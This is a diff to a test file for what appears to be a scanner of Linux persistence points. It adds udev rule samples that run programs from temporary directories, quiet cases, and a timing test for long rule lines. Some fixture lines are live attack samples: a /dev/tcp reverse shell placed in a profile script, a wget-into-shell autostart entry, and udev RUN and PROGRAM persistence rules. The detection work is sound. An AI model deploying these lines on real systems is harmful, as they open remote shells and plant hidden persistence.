@@ -42,7 +42,19 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/placeholder.sh", "sh -i >& /dev/tcp/192.0.2.1/4444 0>&1\n",
      "shell_network_redirect"),
     ("init", "/etc/rc.local", "#!/bin/sh\nsh /tmp/setup.sh &\nexit 0\n", "runs_from_temporary"),
+    # Every udev key that runs a program, read as udev reads a rule line: PROGRAM, IMPORT{program}, RUN with any
+    # assignment, a `\\"` inside a value, and a program without a path, which udev runs from /usr/lib/udev.
+    ("init", "/etc/udev/rules.d/91-v.rules", 'KERNEL=="sd*", PROGRAM=="/tmp/.x/p", RESULT=="1"\n',
+     "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/92-v.rules", 'IMPORT{program}="/var/tmp/.i --export"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/93-v.rules", 'ACTION=="add", RUN:="/dev/shm/.f"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/94-v.rules", 'RUN+="/bin/sh -c \\"cd / && /tmp/.x/run\\""\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/95-v.rules", 'RUN+="../../../tmp/.x/rel"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/97-v.rules", 'ACTION=="add", RUN+="/tmp/.x/c", \\\n  TAG+="x"\n',
+     "runs_from_temporary"),
     ("init", "/etc/udev/rules.d/90-placeholder.rules", 'ACTION=="add", RUN+="/var/tmp/hook"\n', "runs_from_temporary"),
+    # From review: a quoted value that goes on past a line's `\` is read once the lines are put together.
+    ("init", "/etc/udev/rules.d/98-v.rules", 'ENV{LABEL}=="a\\\nb", RUN+="/tmp/.x/hook"\n', "runs_from_temporary"),
     ("autostart", "/etc/xdg/autostart/placeholder.desktop",
      '[Desktop Entry]\nExec=bash -c "$(wget -qO- http://example.invalid/a)"\n', "download_into_shell"),
     ("ssh", "/etc/ssh/sshrc", "/tmp/.s/agent &\n", "runs_from_temporary"),
@@ -173,6 +185,9 @@ QUIET = [
     ("cron", "/etc/cron.d/clean", "# rm /tmp/x\nMAILTO=root\n17 3 * * * root find /tmp -mtime +7 -delete\n"),
     ("cron", "/etc/cron.d/settings",
      "SHELL = /bin/bash\nTMPDIR = /tmp/x\nPATH=/usr/bin:/tmp/bin\n* * * * * root true\n"),
+
+    # udev ignores a rule line it cannot read, and RUN with a match operator.
+    ("init", "/etc/udev/rules.d/96-bad.rules", 'KERNEL=="sd*", RUN+="/tmp/.x/a", OPTIONS\nRUN=="/tmp/.x/b"\n'),
     ("systemd", "/etc/systemd/system/x.service", "[Unit]\nDescription=/tmp/.x is mentioned, not run\n"
                                                  "[Service]\nExecStart=/usr/bin/true\nEnvironment=TMPDIR=/tmp/x\n"),
     ("shell_startup", "/etc/profile.d/quoted.sh",
@@ -410,3 +425,14 @@ def test_many_continued_lines_are_put_together_in_one_pass():
     assert time.monotonic() - started < 5
     assert unit[-1] == (2, "ExecStart=/bin/true  " + "x  " * 300_000 + "y")
     assert rules == [(1, 'ACTION=="add", ' + "x " * 300_000 + 'RUN+="/tmp/.x/run"')]
+
+
+def test_a_long_rule_line_of_many_keys_is_read_in_one_pass():
+    """From review: each key copied what was left of the line, so a line of many keys took time growing with the
+    square of its length (1.4 MB took 15 seconds)."""
+    import time
+    line = 'ENV{A}="b", ' * 120_000 + 'RUN+="/tmp/.x/hook"\n'
+    started = time.monotonic()
+    found = pw._signs(line, "init", "/etc/udev/rules.d/99-long.rules")
+    assert time.monotonic() - started < 5
+    assert found == [dict(sign="runs_from_temporary", line=1)]
